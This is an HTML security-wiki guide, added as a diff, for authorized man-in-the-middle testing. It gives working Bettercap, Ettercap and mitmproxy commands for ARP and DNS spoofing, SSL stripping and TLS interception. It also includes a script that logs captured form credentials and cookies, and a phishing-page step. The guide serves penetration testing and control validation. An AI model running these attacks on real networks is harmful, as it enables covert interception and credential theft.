@@ -1,0 +1,313 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Conducting Man-in-the-Middle Attack Simulation | risks.dev</title>
+<meta name="description" content="Simulates man-in-the-middle attacks using Ettercap, mitmproxy, and Bettercap in authorized environments to intercept, analyze, and modify network...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/conducting-man-in-the-middle-attack-simulation">
+<meta property="og:title" content="Conducting Man-in-the-Middle Attack Simulation | risks.dev">
+<meta property="og:description" content="Simulates man-in-the-middle attacks using Ettercap, mitmproxy, and Bettercap in authorized environments to intercept, analyze, and modify network...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/conducting-man-in-the-middle-attack-simulation">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/network-security">Network security</a></nav>
+<h1>Conducting Man-in-the-Middle Attack Simulation</h1>
+<p class="lead">Simulates man-in-the-middle attacks using Ettercap, mitmproxy, and Bettercap in authorized environments to intercept, analyze, and modify network traffic for testing encryption enforcement, certificate validation, and detection capabilities.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Testing whether applications properly validate TLS certificates and enforce encrypted communications</li>
+<li>Demonstrating the risk of cleartext protocols (HTTP, FTP, Telnet, SMTP) to organization stakeholders</li>
+<li>Validating that HSTS, certificate pinning, and other anti-MITM controls are correctly implemented</li>
+<li>Assessing network detection capabilities for ARP spoofing, DHCP spoofing, and DNS spoofing attacks</li>
+<li>Training incident response teams to identify and respond to MITM attack indicators</li>
+</ul>
+<p><strong>Do not use</strong> on production networks without explicit written authorization and a rollback plan, against systems you do not own or have permission to test, or for intercepting communications of uninvolved third parties.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization specifying in-scope targets and approved MITM techniques</li>
+<li>Bettercap 2.x, Ettercap, and mitmproxy installed on the attacker machine</li>
+<li>Layer 2 access to the same network segment as target hosts</li>
+<li>Custom CA certificate for TLS interception testing (generated specifically for the engagement)</li>
+<li>Wireshark or tshark for capturing and verifying intercepted traffic</li>
+<li>Isolated lab environment or approved production test window with rollback procedures</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-set-up-the-attack-environment">Step 1: Set Up the Attack Environment</h3>
+<pre tabindex="0"><code># Enable IP forwarding
+sudo sysctl -w net.ipv4.ip_forward=1
+sudo sysctl -w net.ipv6.conf.all.forwarding=1
+
+# Disable ICMP redirects
+sudo sysctl -w net.ipv4.conf.all.send_redirects=0
+
+# Generate a CA certificate for TLS interception
+openssl genrsa -out mitm-ca.key 4096
+openssl req -new -x509 -days 30 -key mitm-ca.key -out mitm-ca.crt \
+  -subj &quot;/CN=MITM Test CA/O=Security Assessment/C=US&quot;
+
+# Discover hosts on the target network
+sudo bettercap -iface eth0 -eval &quot;net.probe on; sleep 10; net.show; quit&quot;</code></pre>
+<h3 id="s-step-2-execute-arp-based-mitm-with-bettercap">Step 2: Execute ARP-Based MITM with Bettercap</h3>
+<pre tabindex="0"><code># Start Bettercap with interactive mode
+sudo bettercap -iface eth0
+
+# Enable network probing to discover hosts
+&gt; net.probe on
+
+# Display discovered hosts
+&gt; net.show
+
+# Set target (victim: 192.168.1.50, gateway: 192.168.1.1)
+&gt; set arp.spoof.targets 192.168.1.50
+&gt; set arp.spoof.fullduplex true
+
+# Start ARP spoofing
+&gt; arp.spoof on
+
+# Enable HTTP proxy for traffic inspection
+&gt; set http.proxy.sslstrip true
+&gt; http.proxy on
+
+# Enable HTTPS proxy with certificate interception
+&gt; set https.proxy.certificate mitm-ca.crt
+&gt; set https.proxy.key mitm-ca.key
+&gt; https.proxy on
+
+# Enable DNS spoofing for specific domains
+&gt; set dns.spoof.domains example.com,*.example.com
+&gt; set dns.spoof.address 192.168.1.99
+&gt; dns.spoof on
+
+# Enable credential sniffer
+&gt; set net.sniff.verbose true
+&gt; set net.sniff.filter &quot;tcp port 80 or tcp port 21 or tcp port 110&quot;
+&gt; net.sniff on</code></pre>
+<h3 id="s-step-3-intercept-http-https-traffic-with-mitmproxy">Step 3: Intercept HTTP/HTTPS Traffic with mitmproxy</h3>
+<pre tabindex="0"><code># Start mitmproxy as transparent proxy
+sudo mitmproxy --mode transparent --set confdir=~/.mitmproxy \
+  --set ssl_insecure=true -w mitm_capture.flow
+
+# Configure iptables to redirect traffic through mitmproxy
+sudo iptables -t nat -A PREROUTING -i eth0 -p tcp --dport 80 -j REDIRECT --to-port 8080
+sudo iptables -t nat -A PREROUTING -i eth0 -p tcp --dport 443 -j REDIRECT --to-port 8080
+
+# Use mitmproxy scripting for automated credential extraction
+cat &gt; extract_creds.py &lt;&lt; 'PYEOF'
+&quot;&quot;&quot;mitmproxy script to extract credentials from intercepted traffic.&quot;&quot;&quot;
+from mitmproxy import http
+import json
+
+def request(flow: http.HTTPFlow):
+    if flow.request.method == &quot;POST&quot;:
+        content_type = flow.request.headers.get(&quot;content-type&quot;, &quot;&quot;)
+        if &quot;form&quot; in content_type or &quot;json&quot; in content_type:
+            with open(&quot;captured_forms.log&quot;, &quot;a&quot;) as f:
+                f.write(f&quot;URL: {flow.request.pretty_url}\n&quot;)
+                f.write(f&quot;Data: {flow.request.get_text()}\n&quot;)
+                f.write(&quot;---\n&quot;)
+
+def response(flow: http.HTTPFlow):
+    # Log authentication cookies
+    if &quot;set-cookie&quot; in flow.response.headers:
+        with open(&quot;captured_cookies.log&quot;, &quot;a&quot;) as f:
+            f.write(f&quot;URL: {flow.request.pretty_url}\n&quot;)
+            f.write(f&quot;Cookie: {flow.response.headers['set-cookie']}\n&quot;)
+            f.write(&quot;---\n&quot;)
+PYEOF
+
+sudo mitmproxy --mode transparent -s extract_creds.py -w mitm_capture.flow</code></pre>
+<h3 id="s-step-4-perform-dns-spoofing-and-dhcp-attacks">Step 4: Perform DNS Spoofing and DHCP Attacks</h3>
+<pre tabindex="0"><code># DNS spoofing with Ettercap
+sudo tee /etc/ettercap/etter.dns &lt;&lt; 'EOF'
+# Redirect target domain to attacker's web server
+example.com      A   192.168.1.99
+*.example.com    A   192.168.1.99
+www.example.com  A   192.168.1.99
+EOF
+
+sudo ettercap -T -q -i eth0 -M arp:remote -P dns_spoof /192.168.1.50// /192.168.1.1//
+
+# DHCP spoofing with Bettercap (offer rogue DHCP with attacker as gateway)
+sudo bettercap -iface eth0
+&gt; set dhcp6.spoof.domains example.com
+&gt; dhcp6.spoof on
+
+# Set up a phishing page on the attacker machine
+sudo python3 -m http.server 80 --directory /var/www/phishing/</code></pre>
+<h3 id="s-step-5-validate-detection-and-test-controls">Step 5: Validate Detection and Test Controls</h3>
+<pre tabindex="0"><code># Verify certificate pinning is working on the target application
+# If the app rejects the MITM CA, certificate pinning is effective
+# Check the target machine for certificate errors
+
+# Test HSTS enforcement
+# If browser refuses HTTP connection after initial HTTPS, HSTS is working
+curl -v -k -L http://example.com 2&gt;&amp;1 | grep -i &quot;strict-transport-security&quot;
+
+# Verify IDS detection of ARP spoofing
+# Check Snort/Suricata alerts for ARP anomalies
+grep -i &quot;arp&quot; /var/log/snort/alert_fast.txt
+
+# Check if switch detected the attack (DAI logs)
+# On Cisco switch: show ip arp inspection log
+
+# Test network monitoring tools
+# Verify that Zeek generated appropriate notices
+cat /opt/zeek/logs/current/notice.log | zeek-cut note msg
+
+# Capture evidence of successful/failed interception
+tshark -i eth0 -f &quot;host 192.168.1.50&quot; -w mitm_evidence.pcapng -a duration:300</code></pre>
+<h3 id="s-step-6-clean-up-and-document-results">Step 6: Clean Up and Document Results</h3>
+<pre tabindex="0"><code># Stop all MITM attacks
+# In Bettercap:
+&gt; arp.spoof off
+&gt; http.proxy off
+&gt; https.proxy off
+&gt; dns.spoof off
+&gt; quit
+
+# Restore IP forwarding
+sudo sysctl -w net.ipv4.ip_forward=0
+
+# Remove iptables rules
+sudo iptables -t nat -F PREROUTING
+
+# Verify ARP tables are restored on target hosts
+# The target should re-learn correct MAC addresses via normal ARP
+
+# Force ARP cache refresh (from target machine)
+# arp -d 192.168.1.1 &amp;&amp; ping -c 1 192.168.1.1
+
+# Remove test CA certificate from any systems where it was installed
+# Remove capture files containing sensitive data per engagement agreement
+
+# Generate documentation
+echo &quot;MITM Simulation completed at $(date)&quot; &gt;&gt; mitm_report.txt
+sha256sum mitm_capture.flow mitm_evidence.pcapng &gt;&gt; mitm_report.txt</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Man-in-the-Middle (MITM)</strong></td>
+<td>Attack where the adversary secretly intercepts and potentially alters communication between two parties who believe they are communicating directly</td>
+</tr>
+<tr>
+<td><strong>SSL Stripping</strong></td>
+<td>Downgrade attack that converts HTTPS connections to HTTP by intercepting the initial HTTP request before the TLS upgrade, bypassing encryption</td>
+</tr>
+<tr>
+<td><strong>HSTS (HTTP Strict Transport Security)</strong></td>
+<td>Browser security policy that forces HTTPS connections and prevents SSL stripping by caching the requirement for encrypted connections</td>
+</tr>
+<tr>
+<td><strong>Certificate Pinning</strong></td>
+<td>Application security control that validates server certificates against a pre-configured set of trusted certificates, detecting MITM proxy certificates</td>
+</tr>
+<tr>
+<td><strong>ARP Cache Poisoning</strong></td>
+<td>Layer 2 attack technique that corrupts the ARP cache of target hosts to redirect traffic through the attacker&#39;s machine</td>
+</tr>
+<tr>
+<td><strong>Transparent Proxy</strong></td>
+<td>Proxy that intercepts traffic without requiring client-side configuration, typically using iptables REDIRECT rules to capture traffic destined for standard ports</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>Bettercap 2.x</strong>: Swiss-army knife for network attacks supporting ARP/DNS/DHCP spoofing, HTTP/HTTPS proxying, and credential sniffing with a modular architecture</li>
+<li><strong>mitmproxy</strong>: Interactive TLS-capable proxy for intercepting, inspecting, and modifying HTTP/HTTPS traffic with Python scripting support</li>
+<li><strong>Ettercap</strong>: Legacy MITM tool supporting ARP spoofing, DNS spoofing, and plugin-based traffic manipulation</li>
+<li><strong>sslstrip</strong>: Tool that implements SSL stripping attacks by proxying HTTP-to-HTTPS redirects and serving downgraded HTTP versions</li>
+<li><strong>Wireshark</strong>: Packet analyzer for verifying traffic interception and capturing evidence of successful or failed MITM attempts</li>
+</ul>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-testing-https-enforcement-on-an-internal-web-application">Scenario: Testing HTTPS Enforcement on an Internal Web Application</h3>
+<p><strong>Context</strong>: A development team claims their internal web application enforces HTTPS with HSTS and certificate pinning. The security team needs to verify these controls during an authorized assessment. The application runs on 10.10.20.50 and is accessed by workstations on the 10.10.1.0/24 VLAN.</p>
+<p><strong>Approach</strong>:</p>
+<ol>
+<li>Set up Bettercap on the same VLAN and ARP-spoof a test workstation (10.10.1.100)</li>
+<li>Enable SSL stripping via Bettercap&#39;s HTTP proxy to test whether the application can be downgraded to HTTP</li>
+<li>Enable HTTPS interception with a test CA certificate to test certificate validation</li>
+<li>Attempt to access the application from the test workstation and observe whether the browser or application rejects the connection</li>
+<li>Verify that HSTS headers are present and have appropriate max-age values</li>
+<li>Document that the thick client does not implement certificate pinning (accepts the MITM CA) while the web browser properly rejects it due to HSTS preload</li>
+<li>Recommend implementing certificate pinning in the thick client application</li>
+</ol>
+<p><strong>Pitfalls</strong>:</p>
+<ul>
+<li>Forgetting to enable IP forwarding, causing a denial of service instead of transparent interception</li>
+<li>Testing SSL stripping on an application with HSTS preloaded in the browser and concluding HSTS works, when a fresh browser instance might be vulnerable</li>
+<li>Not cleaning up ARP spoofing after testing, causing intermittent connectivity issues for the target</li>
+<li>Running mitmproxy without the transparent mode flag, requiring manual proxy configuration that changes the test conditions</li>
+</ul>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## MITM Simulation Report
+
+**Test ID**: MITM-2024-001
+**Date**: 2024-03-15 14:00-16:00 UTC
+**Target Application**: https://app.internal.corp (10.10.20.50)
+**Test Workstation**: 10.10.1.100
+**Attacker Machine**: 10.10.1.99
+
+### Control Validation Results
+
+| Control | Status | Details |
+|---------|--------|---------|
+| HTTPS Redirect | PASS | HTTP requests redirect to HTTPS with 301 |
+| HSTS Header | PASS | max-age=31536000; includeSubDomains; preload |
+| SSL Stripping (Browser) | BLOCKED | HSTS prevents downgrade in Chrome/Firefox |
+| SSL Stripping (Thick Client) | VULNERABLE | Client follows HTTP redirect without HSTS |
+| Cert Pinning (Browser) | N/A | Standard CA validation only |
+| Cert Pinning (Thick Client) | VULNERABLE | Accepts MITM CA without validation |
+| IDS Detection | PASS | Snort generated ARP spoof alert in 12 seconds |
+
+### Recommendations
+1. Implement certificate pinning in the thick client (high priority)
+2. Add HSTS preload list submission for the domain
+3. Enable DAI on access-layer switches for Layer 2 protection
+4. Configure application to reject connections from non-pinned certificates</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/network-security">Network security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>conducting-man-in-the-middle-attack-simulation</code></li>
+<li>MITRE ATT&amp;CK: T1557.001, T1557.002, T1040</li>
+<li>NIST CSF: PR.IR-01, DE.CM-01, ID.AM-03, PR.DS-02</li>
+<li>Tools: <a href="/wiki/security-tools#t-bettercap-2-x">Bettercap 2.x</a>, <a href="/wiki/security-tools#t-mitmproxy">mitmproxy</a>, <a href="/wiki/security-tools#t-ettercap">Ettercap</a>, <a href="/wiki/security-tools#t-sslstrip">sslstrip</a>, <a href="/wiki/security-tools#t-wireshark">Wireshark</a></li>
+<li><a href="/skills/conducting-man-in-the-middle-attack-simulation/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/performing-arp-spoofing-attack-simulation">Performing ARP Spoofing Attack Simulation</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/detecting-arp-poisoning-in-network-traffic">Detecting ARP Poisoning in Network Traffic</a></li><li><a href="/wiki/guides/analyzing-network-traffic-with-wireshark">Analyzing Network Traffic with Wireshark</a></li><li><a href="/wiki/guides/configuring-network-segmentation-with-vlans">Configuring Network Segmentation with VLANs</a></li><li><a href="/wiki/guides/configuring-pfsense-firewall-rules">Configuring pfSense Firewall Rules</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
